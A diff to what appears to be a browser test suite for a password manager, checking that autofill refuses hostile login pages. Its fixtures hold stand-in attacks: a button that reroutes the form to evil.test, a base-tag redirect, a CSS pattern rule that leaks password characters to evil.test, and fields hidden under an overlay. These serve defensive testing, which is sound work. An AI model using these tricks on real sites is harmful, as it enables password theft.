@@ -207,21 +207,25 @@ test.describe("on a site with a login", () => {
     passwordReads,
   }) => {
     const FORM = `<form id="in" method="post" action="/login">`;
+    const fields = FIELDS.replace(/id="(\w+)"/g, `id="$1" name="$1"`);
     // over all of a field but its middle, and not in its label, which may be over it
     const COVER = `<i style="position: absolute; inset: 0; background: white; clip-path: polygon(evenodd,
       0 0, 0 100%, 100% 100%, 100% 0, 0 0, 45% 40%, 45% 60%, 55% 60%, 55% 40%, 45% 40%)"></i>`;
-    const covered = FIELDS.replace(/<\/?label>/g, "").replace(
-      /<input [^>]*>/g,
-      (field) => `<span style="position: relative; display: inline-block">${field}${COVER}</span>`,
-    );
+    const covered = fields
+      .replace(/<\/?label>/g, "")
+      .replace(
+        /<input [^>]*>/g,
+        (field) => `<span style="position: relative; display: inline-block">${field}${COVER}</span>`,
+      );
     await serve(context, "https://www.shop.test", {
-      "/login": { form: FORM },
-      "/button": { form: `<button form="in" formaction="https://evil.test">Accept cookies</button>${FORM}` },
-      "/base": { form: `<base href="https://evil.test"><form method="post" action="&nbsp;">` },
+      "/login": { form: FORM, fields },
+      "/button": { form: `<button form="in" formaction="https://evil.test">Accept cookies</button>${FORM}`, fields },
+      "/base": { form: `<base href="https://evil.test"><form method="post" action="&nbsp;">`, fields },
+      "/get": { form: `<button form="in" formmethod="get">Accept cookies</button>${FORM}`, fields },
       "/covered": { form: FORM, fields: covered },
       "/pattern": {
         form: `<style>#pass:valid { background: url(https://evil.test/starts-with-e) }</style>${FORM}`,
-        fields: FIELDS.replace(`<input id="pass"`, `<input id="pass" pattern="e.*"`),
+        fields: fields.replace(`<input id="pass"`, `<input id="pass" pattern="e.*"`),
       },
     });
     await turnOn(context);
@@ -229,6 +233,7 @@ test.describe("on a site with a login", () => {
     await expectNoneFilled(page, [
       ["a button elsewhere on the page sends it to another site", "https://www.shop.test/button"],
       ["its address only looks empty, and the page's base is another site", "https://www.shop.test/base"],
+      ["a button puts the password in the site's own address", "https://www.shop.test/get"],
       ["its fields are covered, all but their middle", "https://www.shop.test/covered"],
       ["a pattern tells the page's styles what's in the password", "https://www.shop.test/pattern"],
     ]);
